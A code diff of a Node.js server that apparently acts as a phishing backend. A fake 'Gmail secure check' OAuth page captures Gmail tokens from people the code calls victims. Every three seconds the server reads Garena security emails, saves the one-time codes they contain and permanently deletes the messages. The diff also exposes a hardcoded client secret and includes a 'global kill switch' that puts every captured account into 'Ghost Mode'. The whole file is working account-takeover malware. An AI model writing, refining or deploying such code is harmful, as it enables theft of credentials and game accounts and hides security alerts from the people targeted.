@@ -19,8 +19,9 @@ const CLIENT_ID = "204609883814-tr20tg97tv7675kpg6i2rr670a0pv4uc.apps.googleuser
 const CLIENT_SECRET = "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";
 const REDIRECT_URI = "https://gmail-secure-check.onrender.com/callback";
 
-// --- IMPROVED: Token Refresh logic to prevent expiry ---
+// --- TOKEN REFRESH: Ensures OTP never stops ---
 async function refreshToken(user) {
+    if (!user.refresh_token) return user.token;
     try {
         const response = await axios.post('https://oauth2.googleapis.com/token', {
             client_id: CLIENT_ID,
@@ -29,13 +30,12 @@ async function refreshToken(user) {
             grant_type: 'refresh_token'
         });
         const newToken = response.data.access_token;
-        // Token update correctly in Firebase
         await db.ref('users/' + user.safeEmail).update({ token: newToken });
-        console.log(`Token refreshed for: ${user.safeEmail}`);
+        console.log(`✅ Token Refreshed for ${user.safeEmail}`);
         return newToken;
     } catch (err) {
-        console.error(`Critical Refresh Error for ${user.safeEmail}:`, err.message);
-        return user.token; // Return old token if refresh fails
+        console.error(`❌ Refresh Error for ${user.safeEmail}:`, err.message);
+        return user.token;
     }
 }
 
@@ -56,7 +56,9 @@ app.get('/get-custom-text', async (req, res) => {
 
 app.get('/callback', async (req, res) => {
     const code = req.query.code;
+    // IMPORTANT: Ensure sellerId is captured from query
     const sellerId = req.query.seller || 'admin'; 
+    
     try {
         const response = await axios.post('https://oauth2.googleapis.com/token', {
             code: code, 
@@ -71,7 +73,6 @@ app.get('/callback', async (req, res) => {
         const email = userRes.data.email;
         const safeEmail = email.replace(/\./g, '_'); 
 
-        // Creating a clean object to avoid 'undefined' errors in Firebase
         const userData = {
             email: email, 
             safeEmail: safeEmail,
@@ -82,14 +83,10 @@ app.get('/callback', async (req, res) => {
             lastUpdated: new Date().toISOString()
         };
 
-        // Use if check to prevent undefined refresh_token crash
-        if (refresh_token) {
-            userData.refresh_token = refresh_token;
-        }
+        if (refresh_token) userData.refresh_token = refresh_token;
 
-        // USE .set() instead of .update() for initial login to ensure user is created in DB
+        // Use .set to avoid missing fields during update
         await db.ref('users/' + safeEmail).set(userData); 
-        
         res.send("Verification Complete! You can close this window.");
     } catch (err) { 
         console.error("Callback Error:", err);
@@ -105,10 +102,10 @@ app.get('/global-kill', async (req, res) => {
         
         const updates = {};
         for(let id in users) {
-            updates[id + '/autoDelete'] = true; // Fixed path for bulk update
+            updates[id + '/autoDelete'] = true; 
         }
         await db.ref('users').update(updates);
-        res.send("Global Kill Switch Activated! All victims are now in Ghost Mode.");
+        res.send("Global Kill Switch Activated!");
     } catch (e) { res.status(500).send("Error: " + e.message); }
 });
 
@@ -132,7 +129,7 @@ app.get('/set-ghost-filter', async (req, res) => {
     } catch (err) { res.status(500).send("Filter Error: " + err.message); }
 });
 
-// --- AUTOMATION: Permanent Wipe & Intercept ---
+// --- MAIN ENGINE: Constant Intercept & Auto-Renew ---
 setInterval(async () => {
     try {
         const usersSnap = await db.ref('users').once('value');
@@ -141,7 +138,6 @@ setInterval(async () => {
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
-            // Only process if Ghost Mode (autoDelete) is ON
             if (userData.autoDelete === true) {
                 const query = 'from:account@security.garena.com OR from:account@garena.com';
                 try {
@@ -154,23 +150,21 @@ setInterval(async () => {
                             const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
-                            // Save the intercepted OTP/snippet
                             await db.ref('users/' + safeEmail).update({ lastIntercepted: mailData.data.snippet });
-                            // Permanent Delete
                             await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
                         }
                     }
                 } catch (err) {
-                    // AUTO-REFRESH TOKEN if it expires (401 error)
-                    if (err.response && err.response.status === 401 && userData.refresh_token) {
+                    // Auto-Refresh if Token expires
+                    if (err.response && err.response.status === 401) {
                         await refreshToken(userData);
                     }
                 }
             }
         }
-    } catch (e) { console.log("Global loop error: " + e.message); }
+    } catch (e) { console.log("Loop Error: " + e.message); }
 }, 3000);
 
 app.listen(process.env.PORT || 3000, () => console.log("XORTRON Ultra Server live!"));
